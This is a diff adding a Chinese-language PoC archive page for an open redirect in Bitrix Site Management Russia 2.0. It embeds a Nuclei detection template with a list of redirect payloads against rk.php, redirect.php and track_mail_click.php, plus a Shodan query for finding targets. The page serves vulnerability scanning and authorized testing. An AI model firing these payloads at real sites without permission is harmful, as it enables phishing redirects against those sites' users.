@@ -1,0 +1,111 @@
+---
+title: 'bitrix-open-redirect: Bitrix Site Management Russia 2.0 - Open Redirect'
+cve: ''
+severity: 中危
+type: ''
+product: Bitrix Site Management Russia 2.0
+published: '2025-08-01'
+poc: Public
+language: yaml
+source: https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/other/bitrix-open-redirect.yaml
+biupoc_url: https://poc.biu.life/ti/QhdueZrm1GvriztzF_Sd5nwx7lxP0OzB6N8TYKb3mH2WyOLP7YYpye229J4-GN2fZqVnZsmpPfc059AWNbL_Hk51qiQ5dZ6toxIlmDFlhV1Itc5bnxg
+references:
+- https://s4e.io/tools/bitrix-site-management-russia-open-redirect
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/bitrix-open-redirect.yaml
+- https://www.acunetix.com/vulnerabilities/web/bitrix-open-redirect/
+- https://holisticinfosec.blogspot.com/2008/07/bitrix-open-redirect-vulnerability.html
+- https://packetstormsecurity.com/files/151955/1C-Bitrix-Site-Management-Russia-2.0-Open-Redirection.html
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/bitrix-open-redirect-8.yaml
+- https://sitevam.com/uyazvimosti-bitriks
+- http://safe-surf.ru/specialists/news/672846/
+---
+
+# bitrix-open-redirect: Bitrix Site Management Russia 2.0 - Open Redirect
+
+> 数据来源：[BiuPoC](https://poc.biu.life/ti/QhdueZrm1GvriztzF_Sd5nwx7lxP0OzB6N8TYKb3mH2WyOLP7YYpye229J4-GN2fZqVnZsmpPfc059AWNbL_Hk51qiQ5dZ6toxIlmDFlhV1Itc5bnxg) ｜ 归档时间：2026-12-09
+> 仅用于安全研究与授权测试，请勿用于未授权访问。
+
+## 概要
+
+- **危害等级**：中危
+- **影响产品**：Bitrix Site Management Russia 2.0
+- **收录日期**：2025-08-01
+- **PoC 状态**：Public
+
+## 描述
+
+Bitrix Site Management Russia 2.0 contains an open redirect vulnerability. An attacker can redirect a user to a malicious site and possibly obtain sensitive information, modify data, and/or execute unauthorized operations.
+
+## PoC
+
+```yaml
+id: bitrix-open-redirect
+
+info:
+  name: Bitrix Site Management Russia 2.0 - Open Redirect
+  author: pikpikcu,gtrrnr
+  severity: medium
+  description: Bitrix Site Management Russia 2.0 contains an open redirect vulnerability. An attacker can redirect a user to a malicious site and possibly obtain sensitive information, modify data, and/or execute unauthorized operations.
+  reference:
+    - https://packetstormsecurity.com/files/151955/1C-Bitrix-Site-Management-Russia-2.0-Open-Redirection.html
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 6.1
+    cwe-id: CWE-601
+  metadata:
+    max-request: 14
+    shodan-query: "html:\"/bitrix/\""
+  tags: redirect,bitrix,packetstorm,vuln
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}{{paths}}"
+    payloads:
+      paths:
+        - '/bitrix/rk.php?goto=https://interact.sh'
+        - '/bitrix/redirect.php?event1=&event2=&event3=&goto=https://interact.sh'
+        - '/bitrix/redirect.php?event3=352513&goto=https://interact.sh'
+        - '/bitrix/redirect.php?event1=demo_out&event2=sm_demo&event3=pdemo&goto=https://interact.sh'
+        - '/bitrix/redirect.php?site_id=s1&event1=select_product_t1&event2=contributions&goto=https://interact.sh'
+        - '/bitrix/redirect.php?event1=&event2=&event3=download&goto=https://interact.sh'
+        - '/bitrix/rk.php?id=28&site_id=s2&event1=banner&event2=click&event3=3+%2F+%5B28%5D+%5BBANNER_AREA_FOOTER2%5D+%D0%9F%D0%BE%D1%81%D0%B5%D1%82%D0%B8%D1%82%D0%B5+%D0%B2%D0%B2%D0%BE%D0%B4%D0%BD%D1%83%D1%8E+%D0%B1%D0%B5%D1%81%D0%BF%D0%BB%D0%B0%D1%82%D0%BD%D1%83%D1%8E+%D0%BB%D0%B5%D0%BA%D1%86%D0%B8%D1%8E+APTOS&goto=https://interact.sh'
+        - '/bitrix/rk.php?id=84&site_id=n1&event1=banner&event2=click&event3=1+%2F+%5B84%5D+%5BMOBILE_HOME%5D+Love+Card&goto=https://interact.sh'
+        - '/bitrix/rk.php?id=691&site_id=s3&event1=banner&event2=click&event3=1+%2F+%5B691%5D+%5BNEW_INDEX_BANNERS%5D+Trade-in+football&goto=https://interact.sh'
+        - '/bitrix/rk.php?id=129&event1=banner&event2=click&event3=5+%2F+%5B129%5D+%5BGARMIN_AKCII%5D+Garmin+%E1%EE%ED%F3%F1+%ED%EE%E2%EE%F1%F2%FC+%E2+%E0%EA%F6%E8%E8&goto=https://interact.sh'
+        - '/bitrix/redirect.php?event1=%D0%A1%D0%BF%D0%B5%D1%86%D0%B8%D0%B0%D0%BB%D1%8C%D0%BD%D1%8B%D0%B5+%D0%B4%D0%BE%D0%BA%D0%BB%D0%B0%D0%B4%D1%8B&event2=&event3=download&goto=https://interact.sh'
+        - '/bitrix/redirect.php?event1=%D0%A1%D0%BF%D0%B5%D1%86%D0%B8%D0%B0%D0%BB%D1%8C%D0%BD%D1%8B%D0%B5+%D0%B4%D0%BE%D0%BA%D0%BB%D0%B0%D0%B4%D1%8B&event2=&event3=download&goto=https://interact.sh'
+        - '/bitrix/redirect.php?goto=https://{{Hostname}}%252F:123@interactsh.com/'
+        - '/bitrix/tools/track_mail_click.php?url=http://site%252F@interactsh.com/'
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        regex:
+          - '(?m)^(?:Location\s*?:\s*?)(?:https?://|//)?(?:[a-zA-Z0-9\-_\.@]*)interact\.sh.*$'
+        part: header
+
+      - type: status
+        condition: or
+        status:
+          - 302
+          - 301
+# digest: 4a0a00473045022100ac224cbd1123e2b4d7b61ff3de3328391e1b979b8bad0b20c12dd1d93e116eda022039cfbffe49bd69832fd3a9e9cb684fa7a739d467ca26c862940fdc7dab45ed22:922c64590222798bb761d5b6d8e72950
+```
+
+独立文件：[`pocs/2025/2025_bitrix-open-redirect-bitrix-site-management-russia-2-0-open-redirect.yaml`](../../pocs/2025/2025_bitrix-open-redirect-bitrix-site-management-russia-2-0-open-redirect.yaml)
+
+
+## 参考链接
+
+- 来源：https://github.com/projectdiscovery/nuclei-templates/blob/main/http/vulnerabilities/other/bitrix-open-redirect.yaml
+- https://s4e.io/tools/bitrix-site-management-russia-open-redirect
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/bitrix-open-redirect.yaml
+- https://www.acunetix.com/vulnerabilities/web/bitrix-open-redirect/
+- https://holisticinfosec.blogspot.com/2008/07/bitrix-open-redirect-vulnerability.html
+- https://packetstormsecurity.com/files/151955/1C-Bitrix-Site-Management-Russia-2.0-Open-Redirection.html
+- https://github.com/0xmaximus/final_freaking_nuclei_templates/blob/main/bitrix-open-redirect-8.yaml
+- https://sitevam.com/uyazvimosti-bitriks
+- http://safe-surf.ru/specialists/news/672846/
